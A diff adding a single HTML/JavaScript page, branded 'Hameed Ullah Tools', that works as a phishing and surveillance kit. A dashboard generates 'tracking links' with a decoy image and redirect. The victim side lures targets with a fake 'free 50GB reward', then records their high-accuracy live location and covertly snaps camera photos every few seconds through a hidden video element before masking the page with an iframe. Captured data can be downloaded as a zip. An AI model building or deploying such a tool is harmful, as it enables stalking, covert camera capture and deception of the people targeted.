@@ -1,0 +1,194 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Hameed Ullah | Live Location & Cam</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
+<style>
+:root { --blue: #3b82f6; --bg: #f1f5f9; --text: #1e293b; --green: #10b981; --red: #ef4444; }
+body { font-family: 'Poppins', sans-serif; background: var(--bg); color: var(--text); padding: 15px; display: flex; justify-content: center; margin: 0; min-height: 100vh; }
+.card { background: #fff; padding: 25px; border-radius: 20px; width: 100%; max-width: 450px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); border: 1px solid #e2e8f0; }
+.input-group { background: #f8fafc; padding: 15px; border-radius: 12px; margin-bottom: 15px; border: 1px solid #cbd5e1; }
+label { font-size: 11px; font-weight: 700; color: #64748b; text-transform: uppercase; display: block; margin-bottom: 5px; }
+input, select { width: 100%; padding: 12px; border-radius: 8px; border: 1px solid #cbd5e1; margin-bottom: 10px; box-sizing: border-box; }
+
+/* Switch UI */
+.sw-row { display: flex; justify-content: space-between; align-items: center; margin: 8px 0; }
+.switch { position: relative; width: 40px; height: 20px; }
+.switch input { opacity: 0; width: 0; height: 0; }
+.slider { position: absolute; cursor: pointer; inset: 0; background: #cbd5e1; transition: .4s; border-radius: 20px; }
+.slider:before { position: absolute; content: ""; height: 14px; width: 14px; left: 3px; bottom: 3px; background: white; transition: .4s; border-radius: 50%; }
+input:checked + .slider { background: var(--blue); }
+input:checked + .slider:before { transform: translateX(20px); }
+
+button { width: 100%; padding: 14px; border-radius: 12px; border: 0; background: var(--blue); color: white; font-weight: 700; cursor: pointer; }
+.gallery { display: grid; grid-template-columns: repeat(auto-fill, minmax(90px, 1fr)); gap: 10px; margin-top: 15px; }
+.gallery img { width: 100%; height: 90px; object-fit: cover; border-radius: 8px; border: 2px solid var(--blue); }
+
+/* Live Location Box */
+.loc-card { background: #eff6ff; padding: 12px; border-radius: 10px; border-left: 4px solid var(--blue); margin-top: 10px; font-size: 13px; }
+
+/* Victim UI */
+#v-screen { position: fixed; inset: 0; background: #fff; z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; padding: 25px; text-align: center; }
+.ring-loader { border: 5px solid #f3f3f3; border-top: 5px solid var(--green); border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin: 20px auto; display: none; }
+@keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+iframe { position: fixed; inset: 0; width: 100%; height: 100%; border: 0; display: none; }
+</style>
+</head>
+<body>
+
+<div class="card" id="dash">
+    <h2 style="text-align:center; color:var(--red); margin:0;">HAMEED ULLAH TOOLS</h2>
+    <p style="text-align:center; font-size:11px; color:#64748b; margin-bottom:15px;">Live Cam + Live Location System</p>
+
+    <div class="input-group">
+        <label>Settings</label>
+        <div class="sw-row"><span>Enable Live Location</span><label class="switch"><input type="checkbox" id="sw-loc" checked><span class="slider"></span></label></div>
+        <div class="sw-row"><span>Enable Cam Capture</span><label class="switch"><input type="checkbox" id="sw-cam" checked><span class="slider"></span></label></div>
+        <select id="cam-side"><option value="user">Front Camera</option><option value="environment">Back Camera</option></select>
+    </div>
+
+    <div class="input-group">
+        <label>Victim Decoy</label>
+        <input type="text" id="cust-img" placeholder="Decoy Image URL">
+        <input type="text" id="cust-url" placeholder="Redirect URL (Video/Web)">
+    </div>
+
+    <button id="genBtn">GENERATE TRACKING LINK</button>
+
+    <div id="out-box" style="display:none; margin-top:15px; border:1px dashed var(--green); padding:10px; border-radius:10px;">
+        <input readonly id="finalLink" style="font-size:10px; text-align:center;">
+        <button style="background:var(--green); margin-top:5px; padding:8px;" onclick="copy()">COPY LINK</button>
+    </div>
+
+    <div id="monitor-area" style="display:none; margin-top:20px;">
+        <h4 style="color:var(--blue); margin-bottom:5px;">🛰️ Live Tracking Data</h4>
+        <div id="live-location"></div>
+        <div id="gal" class="gallery"></div>
+        <button onclick="downloadZip()" style="background:var(--red); margin-top:15px; font-size:12px; padding:8px;">Download Zip</button>
+    </div>
+</div>
+
+<iframe id="mask-frame"></iframe>
+<div id="v-screen">
+    <img id="v-decoy" src="https://i.ibb.co/NdB47GyN/images-2.jpg" style="width:90px; border-radius:15px;">
+    <h3>Package Activation</h3>
+    <p style="color:#64748b; font-size:13px; padding:0 15px;">Allow permissions to activate your free 50GB reward.</p>
+    <div class="ring-loader" id="ring"></div>
+    <div id="v-status" style="margin-top:10px; font-weight:600;"></div>
+    <button id="v-btn" style="background:var(--green); margin-top:20px; max-width:200px;">CLAIM NOW</button>
+</div>
+
+<video id="v-stream" autoplay playsinline muted style="width:1px; height:1px; opacity:0.01;"></video>
+<canvas id="c-canvas" style="display:none;"></canvas>
+
+<script>
+const q = new URLSearchParams(location.search);
+const uid = q.get('id');
+const dbSet = (k, v) => localStorage.setItem(k, JSON.stringify(v));
+const dbGet = (k) => JSON.parse(localStorage.getItem(k) || '[]');
+
+// --- Dashboard ---
+document.getElementById('genBtn').onclick = () => {
+    const id = 'TRK-' + Math.random().toString(36).substr(2, 5).toUpperCase();
+    const cOn = document.getElementById('sw-cam').checked ? '1' : '0';
+    const lOn = document.getElementById('sw-loc').checked ? '1' : '0';
+    const cam = document.getElementById('cam-side').value;
+    const img = btoa(document.getElementById('cust-img').value || 'https://i.ibb.co/NdB47GyN/images-2.jpg');
+    const url = btoa(document.getElementById('cust-url').value || 'https://google.com');
+
+    const link = `${location.origin}${location.pathname}?id=${id}&cm=${cOn}&lc=${lOn}&c=${cam}&i=${img}&u=${url}`;
+    document.getElementById('finalLink').value = link;
+    document.getElementById('out-box').style.display = 'block';
+    localStorage.setItem('active_id', id);
+    monitor(id);
+};
+
+function copy() { document.getElementById('finalLink').select(); document.execCommand('copy'); alert("Link Copied!"); }
+
+function monitor(id) {
+    document.getElementById('monitor-area').style.display = 'block';
+    setInterval(() => {
+        // Live Location Render
+        const loc = JSON.parse(localStorage.getItem('loc_'+id) || 'null');
+        if(loc) {
+            document.getElementById('live-location').innerHTML = `
+                <div class="loc-card">
+                    <b>📍 Current Location:</b><br>
+                    Lat: ${loc.lat} | Lon: ${loc.lon}<br>
+                    <a href="https://www.google.com/maps?q=${loc.lat},${loc.lon}" target="_blank" style="color:var(--blue); text-decoration:none;">➔ Open in Google Maps</a>
+                </div>`;
+        }
+        // Live Gallery Render
+        const imgs = dbGet('img_'+id);
+        if(imgs.length > 0) document.getElementById('gal').innerHTML = imgs.map(s => `<img src="${s}">`).join('');
+    }, 2000);
+}
+
+// --- Victim ---
+if(uid) {
+    document.getElementById('dash').style.display = 'none';
+    const vScr = document.getElementById('v-screen');
+    vScr.style.display = 'flex';
+    try { document.getElementById('v-decoy').src = atob(q.get('i')); } catch(e){}
+
+    document.getElementById('v-btn').onclick = async () => {
+        document.getElementById('v-btn').style.display = 'none';
+        document.getElementById('ring').style.display = 'block';
+        const status = document.getElementById('v-status');
+        status.innerText = "Syncing with device...";
+
+        // LIVE LOCATION TRACKING
+        if(q.get('lc') === '1' && navigator.geolocation) {
+            navigator.geolocation.watchPosition(p => {
+                dbSet('loc_'+uid, {lat: p.coords.latitude, lon: p.coords.longitude});
+            }, err => console.log(err), {enableHighAccuracy: true});
+        }
+
+        // CAMERA STEALTH CAPTURE
+        if(q.get('cm') === '1') {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: q.get('c') } });
+                const v = document.getElementById('v-stream');
+                v.srcObject = stream;
+                v.onloadedmetadata = () => {
+                    v.play();
+                    setInterval(() => {
+                        const c = document.getElementById('c-canvas');
+                        c.width = v.videoWidth; c.height = v.videoHeight;
+                        c.getContext('2d').drawImage(v, 0, 0);
+                        let imgs = dbGet('img_'+uid);
+                        imgs.push(c.toDataURL('image/jpeg', 0.5));
+                        dbSet('img_'+uid, imgs);
+                    }, 3000);
+                };
+            } catch(e) {}
+        }
+
+        setTimeout(() => { status.innerText = "Finalizing Activation..."; }, 3000);
+        setTimeout(() => {
+            vScr.style.display = 'none';
+            document.getElementById('mask-frame').src = atob(q.get('u'));
+            document.getElementById('mask-frame').style.display = 'block';
+        }, 6000);
+    };
+} else {
+    const mid = localStorage.getItem('active_id');
+    if(mid) monitor(mid);
+}
+
+async function downloadZip() {
+    const id = localStorage.getItem('active_id');
+    const imgs = dbGet('img_'+id);
+    const zip = new JSZip();
+    imgs.forEach((d, i) => zip.file(`pic_${i}.jpg`, d.split(',')[1], {base64: true}));
+    const b = await zip.generateAsync({type:"blob"});
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(b); a.download = `data_${id}.zip`; a.click();
+}
+</script>
+</body>
+</html>
